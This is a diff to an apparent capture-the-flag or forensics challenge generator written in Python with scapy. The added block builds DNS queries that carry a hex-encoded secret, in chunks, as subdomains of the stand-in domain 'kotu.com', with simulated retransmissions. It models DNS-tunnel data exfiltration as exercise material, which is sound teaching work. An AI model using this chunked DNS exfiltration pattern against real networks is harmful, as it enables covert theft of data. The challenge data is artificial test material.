@@ -253,6 +253,15 @@ def uret():
     for i in range(0, len(m), 60):
         k.dns(m[i:i + 60] + ".t.kotu.com")
     ekle("dns_resim", k)
+    k = yeni()                                          # cevap yok: her sorgu birkaç saniye sonra aynı numarayla yeniden gönderilmiş
+    m = f("dns_tekrar").encode().hex()
+    q = []
+    for i in range(0, len(m), 10):
+        n = random.randrange(65536)
+        q += [(i / 10, i, n), (i / 10 + 5.4, i, n)]
+    for _, i, n in sorted(q):
+        k.ekle(Ether() / IP(src=A, dst="8.8.8.8") / UDP(sport=40000 + i, dport=53) / DNS(id=n, rd=1, qd=DNSQR(qname=m[i:i + 10] + ".kotu.com")), 1)
+    ekle("dns_tekrar", k)
     k = yeni()
     m = b64(f("dns_txt"))
     for i in range(0, len(m), 8):
